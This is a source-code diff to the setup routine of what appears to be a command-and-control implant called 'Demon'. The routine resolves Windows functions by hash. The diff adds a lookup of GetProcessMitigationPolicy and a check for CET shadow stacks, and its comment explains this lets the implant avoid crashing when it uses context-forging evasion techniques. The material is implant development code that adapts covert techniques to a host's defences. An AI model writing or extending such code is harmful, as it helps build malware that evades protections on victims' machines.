@@ -450,6 +450,7 @@ VOID DemonInit( PVOID ModuleInst, PKAYN_ARGS KArgs )
         Instance->Win32.Wow64DisableWow64FsRedirection  = LdrFunctionAddr( Instance->Modules.Kernel32, H_FUNC_WOW64DISABLEWOW64FSREDIRECTION );
         Instance->Win32.Wow64RevertWow64FsRedirection   = LdrFunctionAddr( Instance->Modules.Kernel32, H_FUNC_WOW64REVERTWOW64FSREDIRECTION );
         Instance->Win32.GetModuleHandleA                = LdrFunctionAddr( Instance->Modules.Kernel32, H_FUNC_GETMODULEHANDLEA );
+        Instance->Win32.GetProcessMitigationPolicy      = LdrFunctionAddr( Instance->Modules.Kernel32, H_FUNC_GETPROCESSMITIGATIONPOLICY );
         Instance->Win32.GetSystemTimeAsFileTime         = LdrFunctionAddr( Instance->Modules.Kernel32, H_FUNC_GETSYSTEMTIMEASFILETIME );
         Instance->Win32.GetLocalTime                    = LdrFunctionAddr( Instance->Modules.Kernel32, H_FUNC_GETLOCALTIME );
         Instance->Win32.DuplicateHandle                 = LdrFunctionAddr( Instance->Modules.Kernel32, H_FUNC_DUPLICATEHANDLE );
@@ -457,6 +458,12 @@ VOID DemonInit( PVOID ModuleInst, PKAYN_ARGS KArgs )
         Instance->Win32.WriteConsoleA                   = LdrFunctionAddr( Instance->Modules.Kernel32, H_FUNC_WRITECONSOLEA );
         Instance->Win32.GlobalFree                      = LdrFunctionAddr( Instance->Modules.Kernel32, H_FUNC_GLOBALFREE );
     }
+
+    /* check if we run on a host with user shadow stacks (CET) armed.
+     * everything that forges contexts dies with a shadow stack fastfail
+     * there so the runtime needs to know before any technique gets used */
+    Instance->Session.CetArmed = IsCetArmed();
+    PRINTF( "CetArmed: %d\n", Instance->Session.CetArmed )
 
     /* now that we loaded some of the basic apis lets parse the config and see how we load the rest */
     /* Parse config */
